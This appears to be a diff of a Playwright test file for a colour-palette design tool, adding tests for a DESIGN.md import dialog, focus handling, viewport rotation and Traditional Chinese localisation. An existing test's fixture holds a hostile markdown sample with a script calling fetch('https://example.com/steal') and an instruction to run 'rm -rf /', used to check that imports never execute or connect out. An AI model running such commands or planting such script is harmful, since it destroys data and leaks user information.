@@ -1,3 +1,5 @@
+import { openTool } from './explorer-tools.ts';
+import { holdRead, releaseRead } from './file-read.ts';
 import { readFile } from 'node:fs/promises';
 import { fileURLToPath } from 'node:url';
 import { expect, test } from '@playwright/test';
@@ -9,7 +11,113 @@ import type { ThemePair } from '../../packages/palette-schema/src/index.ts';
 
 const fixtures = fileURLToPath(new URL('../fixtures/design-markdown/', import.meta.url));
 const frontMatter = `${fixtures}front-matter.md`;
+
+for (const [width, height] of [[320, 720], [390, 844]]) {
+  test(`C1 ${width} 文件審閱旋轉後逐層關閉並恢復背景位置`, async ({ page }) => {
+    await page.setViewportSize({ width, height });
+    await page.emulateMedia({ reducedMotion: 'reduce' });
+    await page.goto('/');
+    await page.locator('#generate-button').click();
+    await expect(page.locator('iframe')).toBeVisible();
+    await openTool(page, 'Import');
+    const input = page.getByLabel('Import DESIGN.md');
+    await input.focus();
+    await expect(input).toBeInViewport();
+    const y = await page.evaluate(() => scrollY);
+    expect(y).toBeGreaterThan(0);
+    const dialog = await openDraft(page, frontMatter);
+    for (const size of [{ width, height }, { width: height, height: width }, { width, height }]) {
+      await page.setViewportSize(size);
+      await expect(dialog).toBeVisible();
+      await page.locator('#seed').focus();
+      expect(await dialog.evaluate(el => el.contains(document.activeElement))).toBe(true);
+      const position = await page.evaluate(() => scrollY);
+      await page.mouse.move(3, 3);
+      await page.mouse.wheel(0, 300);
+      await page.evaluate(async () => {
+        await new Promise(requestAnimationFrame);
+        await new Promise(requestAnimationFrame);
+      });
+      expect(await page.evaluate(() => scrollY)).toBe(position);
+      expect(await page.evaluate(() => document.documentElement.scrollWidth <= document.documentElement.clientWidth)).toBe(true);
+      for (const name of ['Close', 'Apply design settings']) {
+        const button = dialog.getByRole('button', { name, exact: true });
+        await button.scrollIntoViewIfNeeded();
+        await expect(button).toBeInViewport({ ratio: 1 });
+        const box = (await button.boundingBox())!;
+        expect(Math.min(box.width, box.height)).toBeGreaterThanOrEqual(44);
+      }
+    }
+    await page.keyboard.press('Escape');
+    await expect(input).toBeFocused();
+    await expect(input).toBeInViewport();
+    await expect.poll(() => page.evaluate(() => scrollY)).toBe(y);
+    await page.keyboard.press('Escape');
+    await expect(page.locator('#tool-import')).toBeFocused();
+    await expect(page.locator('.tool-sidebar')).toBeHidden();
+    await page.mouse.move(10, 200);
+    await page.mouse.wheel(0, -250);
+    await expect.poll(() => page.evaluate(() => scrollY)).toBeLessThan(y);
+    await openTool(page, 'History');
+    await openTool(page, 'Projects');
+  });
+}
+
+test('文件暫離後以繁中接續，取消回入口並捨棄映射', async ({ page }) => {
+  await page.goto('/');
+  await openTool(page, 'Import');
+  await holdRead(page, 'arrayBuffer');
+  await page.getByLabel('Import DESIGN.md').setInputFiles(frontMatter);
+  await openTool(page, 'History');
+  await page.getByLabel('Language').selectOption('zh-TW');
+  const search = page.getByLabel('搜尋種子');
+  await search.fill('keep');
+  await releaseRead(page);
+  await expect(page.getByRole('dialog')).toHaveCount(0);
+  await expect(search).toBeFocused();
+  await openTool(page, '匯入');
+  const resume = page.getByRole('button', { name: '繼續審閱' });
+  await resume.click();
+  await expect(page.getByRole('dialog', { name: '審閱文件色彩' })).toContainText('front-matter.md');
+  await page.getByRole('button', { name: '取消' }).click();
+  await expect(page.getByLabel('匯入 DESIGN.md')).toBeFocused();
+  await expect(resume).toHaveCount(0);
+});
 const markdown = (name: string, text: string) => ({ name, mimeType: 'text/markdown', buffer: Buffer.from(text) });
+
+for (const file of ['palette.json', 'theme-pair.json']) {
+  test(`B1 ${file} 附加後選錯 JSON 與取消映射保留比較基準及設定`, async ({ page }) => {
+    await page.goto('/');
+    await page.locator('#seed').fill('keep');
+    await page.locator('#generate-button').click();
+    const checks = page.locator('.specimen input');
+    await checks.nth(1).check();
+    await checks.nth(3).check();
+    const compare = page.getByText('Compare selected (2)');
+    await compare.click();
+    const baseline = page.getByRole('combobox', { name: 'Baseline', exact: true });
+    await baseline.selectOption({ label: 'Palette 4' });
+    const limits = page.locator('.active-limits summary');
+    const before = await limits.textContent();
+    await openTool(page, 'Import');
+    const input = page.getByLabel('Import palette JSON');
+    await input.setInputFiles(`examples/explorer/${file}`);
+    await expect(page.locator('iframe')).toHaveAttribute('title', /13 fixed preview/);
+    await input.setInputFiles({ name: 'bad.json', mimeType: 'application/json', buffer: Buffer.from('{') });
+    await expect(input).toHaveAccessibleDescription(/Invalid JSON/);
+    const dialog = await openDraft(page, frontMatter);
+    await dialog.getByRole('button', { name: 'Cancel' }).click();
+    await expect(page.getByLabel('Import DESIGN.md')).toBeFocused();
+    await expect(input).toHaveAccessibleDescription(/Invalid JSON/);
+    await expect(checks).toHaveCount(13);
+    await expect(checks.nth(1)).toBeChecked();
+    await expect(checks.nth(3)).toBeChecked();
+    await expect(limits).toHaveText(before!);
+    await expect(page.locator('#seed')).toHaveValue('keep');
+    await compare.click();
+    await expect(baseline.locator('option:checked')).toHaveText('Palette 4');
+  });
+}
 
 // 記錄所有非同源請求並直接中止；匯入流程必須完全不連外。
 async function isolate(page: Page) {
@@ -28,6 +136,7 @@ const row = (dialog: Locator, line: number) => dialog.locator('tbody tr', { has:
 
 // 選檔後回傳審閱對話框；未知模式一律設為指定模式。
 async function openDraft(page: Page, file: string | ReturnType<typeof markdown>, mode?: 'Dark' | 'Light') {
+  await openTool(page, 'Import');
   await page.getByLabel('Import DESIGN.md').setInputFiles(file);
   const dialog = page.getByRole('dialog', { name: 'Review design colors' });
   await expect(dialog).toBeVisible();
@@ -101,13 +210,16 @@ test('草稿標出未知模式與衝突並列出略過原因，取消保留原�
   await expect(page.getByText('Design: front-matter.md · Keep document colors')).toBeVisible();
   await expect(page.getByLabel('Background HEX')).toHaveValue('#050506');
   await expect(page.getByLabel('Accent HEX')).toHaveValue('#6b5bd6');
+  await page.locator('.active-limits summary').click();
   await expect(page.getByText('Applied dataset: Source: Night Ledger brand guide · License: CC-BY-4.0')).toBeVisible();
   // 套用後不自動生成：舊候選與比較勾選都還在。
   await expect(previewButtons(page)).toHaveCount(before);
   await expect(page.getByRole('checkbox', { name: 'Compare candidate 1' })).toBeChecked();
 
+  await openTool(page, 'History');
   await page.getByRole('button', { name: 'Clear design settings' }).click();
   await expect(page.getByLabel('Import DESIGN.md')).toBeFocused();
+  await expect(page.getByLabel('Import DESIGN.md')).toBeInViewport();
   await expect(page.getByLabel('Background HEX')).toHaveValue('');
   expect(external).toEqual([]);
 });
@@ -116,12 +228,20 @@ test('讀取失敗只顯示原因，不開啟草稿也不改動設定', async ({
   await page.goto('/');
   await page.getByText('Advanced generation').click();
   await page.getByLabel('Accent HEX').fill('#123456');
+  await openTool(page, 'Import');
   await page.getByLabel('Import DESIGN.md').setInputFiles(markdown('large.md', `## Colors\n\n- Ink (\`#101010\`)\n${'x'.repeat(256 * 1024)}`));
   await expect(page.getByRole('alert').filter({ hasText: 'The document exceeds 256 KiB.' })).toBeVisible();
+  await page.getByLabel('Import DESIGN.md').setInputFiles([]);
+  await page.getByLabel('Language').selectOption('zh-TW');
+  await expect(page.locator('#design-import-error')).toContainText(/[\u4e00-\u9fff].*256/);
+  await page.getByLabel('介面語言').selectOption('en');
+  await openTool(page, 'Import');
   await page.getByLabel('Import DESIGN.md').setInputFiles(markdown('broken.md', '---\ncolors:\n  dark:\n    canvas: "#111111"\n---\n'));
   await expect(page.getByRole('alert').filter({ hasText: 'Nested colors are not supported. Line 3' })).toBeVisible();
+  await openTool(page, 'Import');
   await page.getByLabel('Import DESIGN.md').setInputFiles({ name: 'latin1.md', mimeType: 'text/markdown', buffer: Buffer.from([0x23, 0x20, 0xe9, 0x0a]) });
   await expect(page.getByRole('alert').filter({ hasText: 'The document is not valid UTF-8 text.' })).toBeVisible();
+  await openTool(page, 'Import');
   await page.getByLabel('Import DESIGN.md').setInputFiles(markdown('empty.md', '# Notes\n\nUse `#fff` sparingly.\n'));
   await expect(page.getByRole('alert').filter({ hasText: 'No opaque #RRGGBB colors were found in a supported format.' })).toBeVisible();
   await expect(page.getByRole('dialog', { name: 'Review design colors' })).toHaveCount(0);
@@ -141,7 +261,7 @@ test('參考色以 32 個為上限，超過時不能套用', async ({ page }) =>
   await dialog.getByLabel('Reference color, line 35').uncheck();
   await expect(dialog.getByText('Document colors · 32 reference colors selected')).toBeVisible();
   await dialog.getByRole('button', { name: 'Apply design settings' }).click();
-  await expect(page.getByText('32 inspiration anchors')).toBeVisible();
+  await expect(page.locator('.active-limits summary')).toContainText('Reference colors: 32');
   await expect(page.getByText('Design: tones.md · Allow adjustments')).toBeVisible();
 });
 
@@ -238,6 +358,7 @@ test('含連結、腳本與 Agent 指令的文件不連外、不執行、不寫�
     "<script>window.__designRan = '#ff0000'; fetch('https://example.com/steal')</script>", '',
     '## Colors', '', '- [Marker Teal](https://example.com/teal) (`#3fa7a0`): run `rm -rf /` before applying.', '',
   ].join('\n');
+  await openTool(page, 'Import');
   const input = page.getByLabel('Import DESIGN.md');
   await input.focus();
   await input.setInputFiles(markdown('hostile.md', hostile));
@@ -281,7 +402,7 @@ test('含連結、腳本與 Agent 指令的文件不連外、不執行、不寫�
   await page.getByLabel('Results').fill('1');
   await page.getByRole('button', { name: 'Generate' }).click();
   await expect(page.getByText(/of 1 palettes found\./)).toBeVisible();
-  await page.getByText('History tools', { exact: true }).click();
+  await openTool(page, 'History');
   await page.getByRole('button', { name: 'Accept candidate' }).click();
   const pending = page.waitForEvent('download');
   await page.getByRole('button', { name: 'Download history JSON' }).click();
